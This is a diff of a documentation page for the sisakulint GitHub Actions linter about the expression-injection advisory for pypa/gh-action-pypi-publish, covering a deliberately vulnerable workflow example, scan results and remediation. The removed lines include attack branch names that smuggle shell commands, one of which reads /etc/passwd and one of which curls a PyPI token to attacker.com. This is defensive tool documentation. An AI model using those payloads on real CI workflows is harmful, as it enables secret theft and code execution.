@@ -5,34 +5,27 @@ weight: 36
 
 # GHSA-vxmw-7h4f-hqxh
 
-## Summary
-| Field | Value |
-|-------|-------|
-| CVE | N/A |
-| Affected Action | pypa/gh-action-pypi-publish |
-| Severity | Low |
-| CVSS Score | 0.0/10 |
-| Vulnerability Type | Expression Injection (CWE-77) |
-| Published | 2024-01-24 |
+## Advisory
 
-## Vulnerability Description
+The PyPI publish composite action expanded potentially attacker-controlled expressions while selecting the repository and ref for a container action. Exploitability depends on the caller’s trigger and how those values are supplied.
 
-The pypa/gh-action-pypi-publish action (all versions < 1.13.0) contains an expression injection vulnerability in its `set-repo-and-ref` composite action step. The action uses GitHub Actions expression expansions (`${{ ... }}`) in contexts that may be attacker-controllable.
+The [GitHub Advisory Database record](https://github.com/advisories/GHSA-vxmw-7h4f-hqxh) is the source for the affected versions and publication date below. Advisory severity is separate from sisakulint finding severity.
 
-The vulnerability exists in this code pattern:
-```yaml
-REF=${{ env.ACTION_REF || env.PR_REF || github.ref_name }}
-```
+| Field | Advisory record |
+|---|---|
+| CVE | Not assigned in the record |
+| Advisory severity | low |
+| Database publication | 2025-09-04 |
 
-When `env.ACTION_REF` and `env.PR_REF` evaluate to empty strings, the expression falls back to `github.ref_name`, which an attacker can control via branch or tag names. Because the expansion uses `${{ ... }}` rather than shell interpolation `${...}`, it bypasses normal shell quoting rules. An attacker could set a malicious branch name like `innocent;cat${IFS}/etc/passwd` to execute arbitrary code within the workflow step context.
+| Package | Affected versions | First patched version in this range |
+|---|---|---|
+| `pypa/gh-action-pypi-publish` | `< 1.13.0` | `1.13.0` |
 
-**Impact Assessment:** The impact is very low because `env.ACTION_REF` should normally take precedence, making the vulnerable code path rarely executed. The action is **not vulnerable** in common configurations using `pull_request`, `release`, or `push: tags` events.
+## Documentation example
 
-**Affected versions:** All versions < 1.13.0
-**Patched versions:** 1.13.0 and later
+This simplified example is retained from the site’s earlier case study. It is not a complete checkout of the affected project or an exact copy of the advisory’s proof of concept. The result below applies only to this YAML.
 
-## Vulnerable Pattern
-
+<!-- sisakulint-case-example:start -->
 ```yaml
 on:
   pull_request_target:
@@ -46,55 +39,46 @@ jobs:
           REF=${{ env.ACTION_REF || env.PR_REF || github.ref_name }}
           echo "VERSION=${REF}" >> $GITHUB_ENV
 ```
+<!-- sisakulint-case-example:end -->
 
-**Attack Vector**: An attacker creates a PR from a branch named:
-```
-'; curl https://attacker.com?secret=${{ secrets.PYPI_TOKEN }}; echo '
-```
+## Reproduced result with v0.4.2
 
-This injects code into the expression that can exfiltrate secrets or execute arbitrary commands.
+This is an offline scan of the single example above, saved as `.github/workflows/example.yml` in an otherwise empty directory. No repository facts, external action files, acceptance file or network access were supplied.
 
-## Safe Pattern
-
-```yaml
-on:
-  pull_request_target:
-
-jobs:
-  safe:
-    runs-on: ubuntu-latest
-    steps:
-      - name: Set version from ref
-        env:
-          REF_NAME: ${{ github.ref_name }}
-          ACTION_REF: ${{ env.ACTION_REF }}
-          PR_REF: ${{ env.PR_REF }}
-        run: |
-          REF="${ACTION_REF:-${PR_REF:-$REF_NAME}}"
-          echo "VERSION=${REF}" >> $GITHUB_ENV
+```sh
+sisakulint --root example-root --format json
 ```
 
-**Mitigation**: Pass untrusted contexts through environment variables instead of directly embedding them in expressions. This prevents expression injection by treating the value as a literal string.
+| Reported kind | Certainty | Severity | Locations |
+|---|---|---|---|
+| [code-injection]({{< ref "docs/rules/code-injection.md" >}}) · `env-unset` | inconclusive | critical | 10:19, 10:37 |
+| [dangerous-triggers]({{< ref "docs/rules/dangerous-triggers.md" >}}) · `token-write` | conditional | high | 6:5 |
+| [permissions]({{< ref "docs/rules/permissions.md" >}}) · `unwritten` | conditional | high | 6:5 |
 
-## sisakulint Detection Result
+Exit code: **10**. Locations are `line:column` in the displayed example. `conditional` requires an unanswered fact; `inconclusive` means the scanner did not establish whether the reported location has the vulnerability. Neither means a confirmed exploit.
 
-```
-script/actions/advisory/GHSA-vxmw-7h4f-hqxh-vulnerable.yaml:9:3: dangerous trigger (critical): workflow uses privileged trigger(s) [pull_request_target] without any security mitigations. These triggers grant write access and secrets access to potentially untrusted code. Add at least one mitigation: restrict permissions (permissions: read-all or permissions: {}), use environment protection, add label conditions, or check github.actor. See https://gh-intel.github.io/lint/docs/rules/dangeroustriggersrulecritical/ [dangerous-triggers-critical]
-script/actions/advisory/GHSA-vxmw-7h4f-hqxh-vulnerable.yaml:17:16: checking out untrusted code from pull request in workflow with privileged trigger 'pull_request_target' (line 9). This allows potentially malicious code from external contributors to execute with access to repository secrets. Use 'pull_request' trigger instead, or avoid checking out PR code when using 'pull_request_target'. See https://gh-intel.github.io/lint/docs/rules/untrustedcheckout/ for more details [untrusted-checkout]
-```
+The conditional results depend on these unanswered facts (JSON conditions from the report):
 
-### Analysis
+- `{"all":[{"eq":true,"query":{"kind":"repo.default-token-write"}},{"eq":true,"query":{"input_path":".github/workflows/example.yml","kind":"repo.pull-request-target-allowed"}}]}`
+- `{"eq":true,"query":{"kind":"repo.default-token-write"}}`
 
-| Detected | Rule | Category Match |
-|----------|------|----------------|
-| Yes | UntrustedCheckoutRule | Yes |
-| Yes | DangerousTriggersCriticalRule | Yes |
+## Relationship to the advisory
 
-**Detection Mechanism**: sisakulint detects the untrusted checkout pattern at line 17 and the dangerous use of `pull_request_target` trigger at line 9 without security mitigations. While the specific expression injection vulnerability in `github.ref_name` is not explicitly detected in this output, the related dangerous patterns are caught by multiple rules.
+The affected implementation is inside an action or reusable workflow. An offline scan of a caller does not read that external implementation. [code-injection]({{< ref "docs/rules/code-injection.md" >}}), [untrusted-checkout]({{< ref "docs/rules/untrusted-checkout.md" >}}) may identify related visible patterns, but generic trigger, permission and tag findings are not detection of this advisory’s underlying defect.
 
-## References
-- [GitHub Advisory](https://github.com/advisories/GHSA-vxmw-7h4f-hqxh)
-- [PyPA Security Advisory](https://github.com/pypa/gh-action-pypi-publish/security/advisories/GHSA-vxmw-7h4f-hqxh)
-- [Patch Commit](https://github.com/pypa/gh-action-pypi-publish/commit/77db1b7cf7dcea2e403bb4350516284282740dd6)
-- [Vulnerable Code Permalink](https://github.com/pypa/gh-action-pypi-publish/blob/db8f07d3871a0a180efa06b95d467625c19d5d5f/action.yml#L114-L125)
-- [sisakulint: CodeInjectionRule]({{< ref "../rules/codeinjectioncritical.md" >}})
+The [known-vulnerable-actions]({{< ref "docs/rules/known-vulnerable-actions.md" >}}) rule is fact-dependent and is skipped by this default offline run. Use action/advisory facts or an online scan to evaluate version matches. A database match and a demonstrated exploit are different conclusions.
+
+## Remediation
+
+Use a patched release of the affected package listed above, then review the actual workflow and action inputs. Where attacker text is needed as data, pass it through an appropriate data interface rather than inserting it into shell or JavaScript source. Review the action’s implementation as well as the caller.
+
+A rule appearing in a result does not imply an automatic fix is available. Consult the current rule page for its fix kinds and review requirements.
+
+## Sources and reproducibility
+
+- [Primary advisory](https://github.com/advisories/GHSA-vxmw-7h4f-hqxh)
+- [v0.4.2 README](https://github.com/gh-intel/sisakulint/blob/v0.4.2/README.md) and [migration guide](https://github.com/gh-intel/sisakulint/blob/v0.4.2/MIGRATION.md)
+- [Released code-injection implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/codeinjection.go)
+- [Released untrusted-checkout implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/untrustedcheckout.go)
+- [Released known-vulnerable-actions implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/knownvulnerableactions.go)
+- [Case-example methodology]({{< ref "docs/advisory/_index.md" >}}#reproducing-the-examples)
